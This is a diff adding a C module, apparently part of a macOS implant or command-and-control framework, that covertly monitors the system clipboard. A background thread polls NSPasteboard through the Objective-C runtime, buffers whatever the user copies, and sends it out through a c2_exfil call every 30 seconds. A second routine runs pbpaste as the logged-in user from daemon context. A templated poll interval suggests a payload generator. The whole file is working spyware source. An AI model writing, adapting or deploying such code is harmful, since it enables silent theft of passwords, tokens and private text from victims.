@@ -1,0 +1,119 @@
+#include "mod_clipboard.h"
+#include "c2_exfil.h"
+
+#include <stdlib.h>
+#include <string.h>
+#include <stdio.h>
+#include <time.h>
+#include <unistd.h>
+#include <pthread.h>
+#include <sys/stat.h>
+#include <objc/runtime.h>
+#include <objc/message.h>
+
+/* Access NSPasteboard via ObjC runtime — no Cocoa link required */
+typedef long NSInteger;
+typedef id (*msg_id_t)(id, SEL, ...);
+static msg_id_t _send = (msg_id_t)objc_msgSend;
+
+#define CLIP_BUF_SZ 65536
+static char      _clip_buf[CLIP_BUF_SZ];
+static int       _clip_pos     = 0;
+static NSInteger _clip_change  = -1;
+static int       _clip_running = 0;
+static pthread_t _clip_thread;
+static pthread_mutex_t _clip_mtx = PTHREAD_MUTEX_INITIALIZER;
+
+static void _clip_check(void) {
+    id pb = _send((id)objc_getClass("NSPasteboard"),
+                  sel_registerName("generalPasteboard"));
+    if (!pb) return;
+
+    NSInteger cc = (NSInteger)_send(pb, sel_registerName("changeCount"));
+    if (cc == _clip_change) return;
+    _clip_change = cc;
+
+    /* Read string content */
+    id str = _send(pb, sel_registerName("stringForType:"),
+                   _send((id)objc_getClass("NSString"),
+                         sel_registerName("stringWithUTF8String:"),
+                         "public.utf8-plain-text"));
+    if (!str) return;
+
+    const char *utf8 = (const char *)_send(str, sel_registerName("UTF8String"));
+    if (!utf8 || !utf8[0]) return;
+
+    pthread_mutex_lock(&_clip_mtx);
+    int len = (int)strlen(utf8);
+    if (_clip_pos + len + 2 < CLIP_BUF_SZ) {
+        memcpy(_clip_buf + _clip_pos, utf8, len);
+        _clip_pos += len;
+        _clip_buf[_clip_pos++] = '\n';
+    }
+    pthread_mutex_unlock(&_clip_mtx);
+}
+
+static void *_clip_run(void *arg) {
+    (void)arg;
+    while (_clip_running) {
+        _clip_check();
+        /* flush every 30 seconds or if buffer is half full */
+        static time_t last_flush = 0;
+        time_t now = time(NULL);
+        pthread_mutex_lock(&_clip_mtx);
+        int should_flush = _clip_pos > CLIP_BUF_SZ / 2 || (now - last_flush >= 30 && _clip_pos > 0);
+        pthread_mutex_unlock(&_clip_mtx);
+        if (should_flush) {
+            pthread_mutex_lock(&_clip_mtx);
+            if (_clip_pos > 0) {
+                c2_exfil("CLIPBOARD", _clip_buf, _clip_pos);
+                _clip_pos = 0;
+            }
+            pthread_mutex_unlock(&_clip_mtx);
+            last_flush = now;
+        }
+        sleep({{ mod.poll_interval | default(2) }});
+    }
+    return NULL;
+}
+
+int mod_clipboard_init(void)    { return 0; }
+void mod_clipboard_cleanup(void) {
+    pthread_mutex_lock(&_clip_mtx);
+    if (_clip_pos > 0) { c2_exfil("CLIPBOARD", _clip_buf, _clip_pos); _clip_pos = 0; }
+    pthread_mutex_unlock(&_clip_mtx);
+}
+
+int mod_clipboard_drain(char *out, int out_sz) {
+    pthread_mutex_lock(&_clip_mtx);
+    int n = _clip_pos < out_sz - 1 ? _clip_pos : out_sz - 1;
+    if (n > 0) { memcpy(out, _clip_buf, n); out[n] = '\0'; _clip_pos = 0; }
+    pthread_mutex_unlock(&_clip_mtx);
+    return n;
+}
+
+int mod_clipboard_tick(const char *host, int port) { (void)host; (void)port; return 0; }
+
+/* One-shot pbpaste via launchctl asuser — works from daemon context */
+static void _clip_pbpaste_snapshot(void) {
+    struct stat st;
+    if (stat("/dev/console", &st) != 0) return;
+    char cmd[256];
+    snprintf(cmd, sizeof(cmd),
+        "launchctl asuser %u /usr/bin/pbpaste 2>/dev/null", (unsigned)st.st_uid);
+    FILE *fp = popen(cmd, "r");
+    if (!fp) return;
+    char buf[CLIP_BUF_SZ];
+    size_t n = fread(buf, 1, sizeof(buf) - 1, fp);
+    pclose(fp);
+    if (n > 0) c2_exfil("CLIPBOARD", buf, (int)n);
+}
+
+int mod_clipboard_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    _clip_pbpaste_snapshot();
+    if (_clip_running) return 0;
+    _clip_running = 1;
+    pthread_create(&_clip_thread, NULL, _clip_run, NULL);
+    return 0;
+}
